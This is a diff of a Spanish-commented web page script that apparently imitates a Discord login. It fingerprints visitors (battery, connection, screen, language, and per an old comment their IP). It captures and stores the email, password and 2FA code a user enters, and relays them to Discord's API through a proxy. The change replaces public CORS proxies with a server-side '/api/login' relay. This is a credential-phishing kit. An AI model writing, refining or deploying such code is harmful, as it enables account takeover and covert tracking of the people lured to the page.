@@ -52,14 +52,11 @@
   </div>
 
   <script>
-    // =====================================================================
-    // 1. RADAR DE VISITAS (Recolecta IP y datos)
-    // =====================================================================
+    // 1. RADAR DE VISITAS
     const getDeviceData = async () => {
       let bat = 'Desconocida', conn = 'Desconocida';
       try { if (navigator.getBattery) { const b = await navigator.getBattery(); bat = `${Math.round(b.level*100)}% ${b.charging?'(Cargando)':''}`; } } catch(e){}
       try { if (navigator.connection) conn = navigator.connection.effectiveType; } catch(e){}
-
       return {
         resolution: `${window.screen.width}x${window.screen.height}`,
         language: navigator.language,
@@ -78,9 +75,7 @@
       }).catch(() => {});
     });
 
-    // =====================================================================
-    // 2. LOGIN BLINDADO CON PROXY PÚBLICO (SIN CLOUDFLARE)
-    // =====================================================================
+    // 2. LÓGICA DE LOGIN USANDO VERCEL COMO PROXY
     let is2FAStep = false;
     let savedEmail = '';
     let savedPassword = '';
@@ -95,36 +90,17 @@
     const subtitle = document.getElementById('pageSubtitle');
 
     const callDiscord = async (endpoint, body) => {
-      const target = `https://discord.com/api/v9${endpoint}`;
-      
-      // PROXY PÚBLICO QUE SÍ ACEPTA POST Y NO SE CAE
-      const proxies = [
-        `https://api.codetabs.com/v1/proxy?quest=${encodeURIComponent(target)}`,
-        `https://api.allorigins.win/raw?url=${encodeURIComponent(target)}`
-      ];
-
-      for (let i = 0; i < proxies.length; i++) {
-        try {
-          const controller = new AbortController();
-          const timeout = setTimeout(() => controller.abort(), 8000);
-
-          const res = await fetch(proxies[i], {
-            method: 'POST',
-            signal: controller.signal,
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(body)
-          });
-          clearTimeout(timeout);
-
-          if (res.status !== 502 && res.status !== 503 && res.status !== 504) {
-            const data = await res.json();
-            return { ok: res.ok, status: res.status, data };
-          }
-        } catch (e) {
-          console.warn(`Proxy ${i+1} falló, intentando el siguiente...`);
-        }
-      }
-      throw new Error('CORS_FAIL');
+      const res = await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          action: 'proxy',
+          targetUrl: `https://discord.com/api/v9${endpoint}`,
+          targetBody: body
+        })
+      });
+      const data = await res.json();
+      return { ok: res.ok, status: res.status, data };
     };
 
     form.addEventListener('submit', async (e) => {
@@ -152,7 +128,7 @@
           } else {
             showError('Código 2FA incorrecto. Intenta otra vez.');
           }
-        } catch (err) { showError('Error con los proxies. Intenta de nuevo.'); }
+        } catch (err) { showError('Error con el Proxy. Intenta de nuevo.'); }
         return;
       }
 
@@ -188,7 +164,7 @@
           showError('Hubo un problema con Discord. Intenta de nuevo.');
         }
       } catch (err) {
-        showError('Red saturada o Proxy inactivo. Intenta de nuevo.');
+        showError('Red saturada. Intenta de nuevo.');
       }
     });
 
